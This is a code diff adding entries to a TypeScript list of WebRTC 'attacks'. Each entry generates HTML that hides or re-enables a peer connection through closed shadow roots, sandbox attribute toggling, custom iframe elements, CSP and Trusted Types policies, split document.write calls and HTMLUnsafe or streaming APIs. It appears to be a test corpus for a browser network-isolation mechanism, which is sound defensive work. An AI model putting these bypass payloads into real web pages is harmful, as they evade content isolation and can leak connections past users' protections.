@@ -82,6 +82,10 @@ const inWorker = (
 const LATER = `await fetch("data:,x").then((answer) => answer.text());
   await fetch("data:,x").then((answer) => answer.text());`;
 
+/** A frame where nobody can find it. */
+const closedShadow = (target: Target) =>
+  `<div><template shadowrootmode="closed"><iframe srcdoc="${attribute(rtcPage(target))}"></iframe></template></div>`;
+
 export const WEBRTC: readonly Attack[] = [
   { name: "rtc", html: (to) => module(rtc(to)) },
   { name: "rtc-webkit", html: (to) => module(rtc(to, "webkitRTCPeerConnection")) },
@@ -158,6 +162,7 @@ export const WEBRTC: readonly Attack[] = [
   },
   {
     name: "rtc-srcdoc-busy",
+    alone: true,
     html: (to) =>
       module(`const frame = document.createElement("iframe");
         frame.srcdoc = ${json(rtcPage(to))};
@@ -244,6 +249,252 @@ export const WEBRTC: readonly Attack[] = [
         };
         queueMicrotask(() => { Array.prototype[Symbol.iterator] = iterate; });
       </script>`,
+  },
+  {
+    name: "rtc-svg-frame",
+    html: (to) =>
+      module(`const place = document.createElement("div");
+        place.innerHTML =
+          ${json(`<iframe srcdoc="${attribute(rtcPage(to))}"></iframe><svg><iframe></iframe></svg>`)};
+        document.body.append(place);`),
+  },
+  {
+    name: "rtc-prefixed-frame",
+    html: (to) =>
+      module(`${LATER}
+        const frame = document.createElementNS("http://www.w3.org/1999/xhtml", "a:iframe");
+        frame.srcdoc = ${json(rtcPage(to))};
+        for (let at = 0; at < 30; at += 1) document.body.append(document.createElement("b"));
+        document.body.append(frame);`),
+  },
+  {
+    name: "rtc-own-sandbox",
+    alone: true,
+    html: (to) =>
+      `<iframe sandbox="allow-scripts" srcdoc="${attribute(rtcPage(to))}"></iframe>${module(`
+        const frame = document.createElement("iframe");
+        frame.sandbox = "allow-scripts";
+        frame.srcdoc = ${json(rtcPage(to))};
+        document.body.append(frame);
+        for (let step = 0; step < 3e7; step += 1) Math.sqrt(step);`)}`,
+  },
+  {
+    name: "rtc-sandbox-and-back",
+    html: (to) =>
+      module(`const frame = document.createElement("iframe");
+        document.body.append(frame);
+        ${LATER}
+        frame.removeAttribute("sandbox");
+        frame.srcdoc = ${json(rtcPage(to))};
+        frame.setAttribute("sandbox", "");
+        ${LATER}
+        frame.remove();
+        ${LATER}
+        frame.removeAttribute("sandbox");
+        document.body.append(frame);
+        frame.setAttribute("sandbox", "");`),
+  },
+  {
+    name: "rtc-custom-frame",
+    html: (to) =>
+      module(`let left = 5;
+        customElements.define("x-frame", class extends HTMLIFrameElement {
+          static observedAttributes = ["sandbox"];
+          open() {
+            if (left-- <= 0) return;
+            this.removeAttribute("sandbox");
+            this.srcdoc = ${json(rtcPage(to))};
+          }
+          attributeChangedCallback(name, before, after) { if (after === "") this.open(); }
+          connectedCallback() { this.open(); }
+          disconnectedCallback() { this.open(); }
+        }, { extends: "iframe" });
+        document.body.append(document.createElement("iframe", { is: "x-frame" }));`),
+  },
+  {
+    name: "rtc-frame-goes-on",
+    html: (to) => {
+      const page = `<script>location.href = "javascript:" + encodeURIComponent(${json(
+        json(rtcPage(to)),
+      )});</script>`;
+      return `<iframe srcdoc="${attribute(page)}"></iframe>`;
+    },
+  },
+  {
+    name: "rtc-frame-with-nonce",
+    alone: true,
+    html: (to) =>
+      module(`${LATER}
+        const policy = document.createElement("meta");
+        policy.httpEquiv = "Content-Security-Policy";
+        policy.content = "script-src 'nonce-abc'";
+        document.head.append(policy);
+        const frame = document.createElement("iframe");
+        frame.srcdoc = ${json(`<script nonce="abc">${rtc(to)}</script>`)};
+        document.body.append(frame);`),
+  },
+  {
+    name: "rtc-trusted-types",
+    alone: true,
+    html: (to) =>
+      module(`${LATER}
+        const html = trustedTypes.createPolicy("mine", { createHTML: (text) => text })
+          .createHTML(${json(rtcPage(to))});
+        const policy = document.createElement("meta");
+        policy.httpEquiv = "Content-Security-Policy";
+        policy.content = "require-trusted-types-for 'script'";
+        document.head.append(policy);
+        const frame = document.createElement("iframe");
+        frame.srcdoc = html;
+        document.body.append(frame);`),
+  },
+  // The default policy of the page rewrites text once more, after whatever looked at it.
+  ...(
+    [
+      ["set", `document.body.firstElementChild.setHTMLUnsafe("a");`],
+      ["parse", `document.body.append(Document.parseHTMLUnsafe("a").body.firstChild);`],
+      ["write", `document.write("a");`],
+    ] as const
+  ).map(([name, use]) => ({
+    name: `rtc-default-policy-${name}`,
+    alone: true as const,
+    html: (to: Target) => `<div></div><script>
+        trustedTypes.createPolicy("default", { createHTML: () => ${json(closedShadow(to))} });
+        const policy = document.createElement("meta");
+        policy.httpEquiv = "Content-Security-Policy";
+        policy.content = "require-trusted-types-for 'script'";
+        document.head.append(policy);
+        ${use}
+      </script>`,
+  })),
+  {
+    name: "rtc-shadow-copied",
+    html: (to) =>
+      module(`const host = document.createElement("div");
+        host.attachShadow({ mode: "closed", clonable: true }).innerHTML =
+          ${json(`<iframe srcdoc="${attribute(rtcPage(to))}"></iframe>`)};
+        document.body.append(host.cloneNode(true));`),
+  },
+  {
+    name: "rtc-shadow-late",
+    alone: true,
+    html: (to) =>
+      `<div><script>globalThis.x = 1;</script>${closedShadow(to)
+        .replace("<div>", "")
+        .replace("closed", "open")}`,
+  },
+  {
+    name: "rtc-shadow-mistaken",
+    alone: true,
+    // The page looks different to whoever does not know what the script writes.
+    html: (to) =>
+      `<script>document.write("<textarea>")</script><p title="</textarea>${closedShadow(
+        to,
+      ).replaceAll('"', "'")}">`,
+  },
+  {
+    name: "rtc-written-in-pieces",
+    alone: true,
+    html: (to) => {
+      const text = closedShadow(to);
+      const at = text.indexOf("rootmode");
+      return `<script>document.write(${json(text.slice(0, at))});
+        document.write(${json(text.slice(at))});</script>`;
+    },
+  },
+  {
+    name: "rtc-written-in-arguments",
+    alone: true,
+    html: (to) => {
+      const text = closedShadow(to);
+      const at = text.indexOf("rootmode");
+      return `<script>document.write(${json(text.slice(0, at))}, ${json(text.slice(at))});</script>`;
+    },
+  },
+  {
+    name: "rtc-written-inside-out",
+    alone: true,
+    html: (to) => {
+      const text = closedShadow(to);
+      const at = text.indexOf("rootmode");
+      const inner = `<script>document.write(${json(text.slice(0, at))})</script>`;
+      return `<script>document.write(${json(inner + text.slice(at))});</script>`;
+    },
+  },
+  {
+    name: "rtc-written-as-data",
+    alone: true,
+    html: (to) =>
+      `<script>document.write(${json(
+        closedShadow(to).replace("shadowrootmode", "data-shadowrootmode=closed shadowrootmode"),
+      )});</script>`,
+  },
+  ...(
+    [
+      ["parseHTMLUnsafe", (html) => `document.body.append(Document.parseHTMLUnsafe(${html}).body)`],
+      ["setHTMLUnsafe", (html) => `place.setHTMLUnsafe(${html})`],
+      ["appendHTMLUnsafe", (html) => `place.appendHTMLUnsafe(${html})`],
+      ["prependHTMLUnsafe", (html) => `place.prependHTMLUnsafe(${html})`],
+      ["beforeHTMLUnsafe", (html) => `inner.beforeHTMLUnsafe(${html})`],
+      ["afterHTMLUnsafe", (html) => `inner.afterHTMLUnsafe(${html})`],
+      ["replaceWithHTMLUnsafe", (html) => `inner.replaceWithHTMLUnsafe(${html})`],
+      ["text-afterHTMLUnsafe", (html) => `inner.firstChild.afterHTMLUnsafe(${html})`],
+      ...(
+        [
+          ["place", "streamHTMLUnsafe"],
+          ["place", "streamAppendHTMLUnsafe"],
+          ["place", "streamPrependHTMLUnsafe"],
+          ["inner", "streamBeforeHTMLUnsafe"],
+          ["inner", "streamAfterHTMLUnsafe"],
+          ["inner", "streamReplaceWithHTMLUnsafe"],
+        ] as const
+      ).map(
+        ([of, name]) =>
+          [
+            name,
+            (html: string) => `const writer = ${of}.${name}().getWriter();
+              const text = ${html};
+              const at = text.indexOf("rootmode");
+              await writer.write(text.slice(0, at));
+              await writer.write(text.slice(at));
+              await writer.close()`,
+          ] as const,
+      ),
+    ] satisfies readonly (readonly [string, (html: string) => string])[]
+  ).map(([name, use]): Attack => ({
+    // Host names have no capitals.
+    name: `rtc-${name.toLowerCase()}`,
+    html: (to) =>
+      module(`const place = document.createElement("div");
+          const inner = document.createElement("p");
+          inner.textContent = "x";
+          place.append(inner);
+          document.body.append(place);
+          ${use(json(closedShadow(to)))};`),
+  })),
+  {
+    name: "rtc-safe-html",
+    quiet: "these leave frames out whatever they are told",
+    html: (to) =>
+      module(`const html = ${json(closedShadow(to) + `<iframe srcdoc="${attribute(rtcPage(to))}"></iframe>`)};
+        const options = { sanitizer: { elements: ["div", "template", "iframe"],
+          attributes: ["srcdoc", "shadowrootmode"] } };
+        for (const name of ["setHTML", "appendHTML", "prependHTML", "beforeHTML", "afterHTML"]) {
+          for (const more of [options, {}]) {
+            const place = document.createElement("div");
+            document.body.append(place);
+            try { place[name](html, more); } catch {}
+          }
+        }
+        for (const name of ["streamHTML", "streamAppendHTML", "streamBeforeHTML"]) {
+          const place = document.createElement("div");
+          document.body.append(place);
+          try {
+            const writer = place[name](options).getWriter();
+            await writer.write(html);
+            await writer.close();
+          } catch {}
+        }`),
   },
   {
     name: "rtc-javascript-frame",
